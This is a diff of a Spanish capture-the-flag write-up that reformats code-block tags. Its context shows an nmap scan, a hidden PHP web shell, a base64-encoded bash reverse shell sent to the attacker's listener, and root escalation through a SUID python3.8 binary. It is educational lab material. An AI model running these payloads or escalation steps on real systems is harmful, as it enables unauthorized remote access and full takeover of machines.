@@ -26,7 +26,7 @@ Sigo enumerando con nmap para ver qué puertos tiene abiertos.
 
 `nmap -sVC -p- --min-rate 5000 172.17.0.2 -oG escaneo`
 
-```
+```text
 22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey: 
 |   3072 0d:09:9d:0f:dc:43:54:cd:39:a9:e2:d6:81:74:40:e8 (RSA)
@@ -41,7 +41,7 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 Puertos encontrados tras la enumeración.
 
-```
+```text
 SSH/22
 Apache/80
 ```
@@ -56,7 +56,7 @@ Empiezo haciendo un curl para ver qué contiene la página a detalle.
 
 `curl 172.17.0.2`
 
-```
+```html
 <!DOCTYPE html> <html lang="es"> <head>     <meta charset="UTF-8">     <title>The Walking Dead - CTF</title>     <style>         body {             background-color: black;             color: red;             font-family: 'Courier New', monospace;             text-align: center;             margin: 0;             padding: 0;             height: 100vh;             display: flex;             flex-direction: column;             justify-content: center;             align-items: center;         }         h1 {             font-size: 50px;             text-shadow: 3px 3px 10px darkred;         }         p {             font-size: 20px;         }         .blood-drip {             font-size: 25px;             text-shadow: 3px 3px 10px darkred;             animation: blink 1s infinite alternate;         }         @keyframes blink {             from { opacity: 1; }             to { opacity: 0.5; }         }         audio {             margin-top: 20px;         }         .hidden-link {             display: none;         }     </style> </head> <body>     <h1>The Walking Dead - CTF</h1>     <p class="blood-drip">Survive... if you can.</p>     <audio autoplay loop>         <source src="walking_dead_theme.mp3" type="audio/mpeg">         Tu navegador no soporta el audio.     </audio>     <p class="hidden-link"><a href="hidden/.shell.php">Access Panel</a></p> </body> </html>
 ```
 
@@ -78,7 +78,7 @@ Empiezo poniendo el listener:
 `nc -lvnp 4444`
 
 Mando el payload:
-```
+```text
 http://172.17.0.2/hidden/.shell.php?cmd=echo%20YmFzaCAtaSA%2BJiAvZGV2L3RjcC8xNzIuMTcuMC4xLzQ0NDQgMD4mMQ%3D%3D%20%7C%20base64%20%2Dd%20%7C%20bash
 ```
 
@@ -92,7 +92,7 @@ Payload:
 Una vez dentro uso el comando `id` y veo que estamos como el usuario `www-data`.
 
 
-```
+```bash
 id
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
@@ -101,7 +101,7 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ## Escalada de privilegios
 
 Empiezo con `sudo -l`
-```
+```bash
 sudo -l
 sudo -l
 sudo: a terminal is required to read the password; either use the -S option to read from standard input or configure an askpass helper
@@ -112,7 +112,7 @@ Veo que no se puede.
 Sigo con los binarios SUID.
 
 `find / -perm -4000 2>/dev/null`
-```
+```text
 /usr/bin/passwd
 /usr/bin/chfn
 /usr/bin/umount
@@ -133,7 +133,7 @@ Aquí veo algo interesante en los binarios SUID hay uno llamado  `/usr/bin/pytho
 
 Una vez visto esto voy a escalar privilegios usando este SUID usando la librería os.
 
-```
+```bash
 /usr/bin/python3.8 -c 'import os; os.setuid(0); os.setgid(0); os.system("/bin/sh")'
 whoami
 root
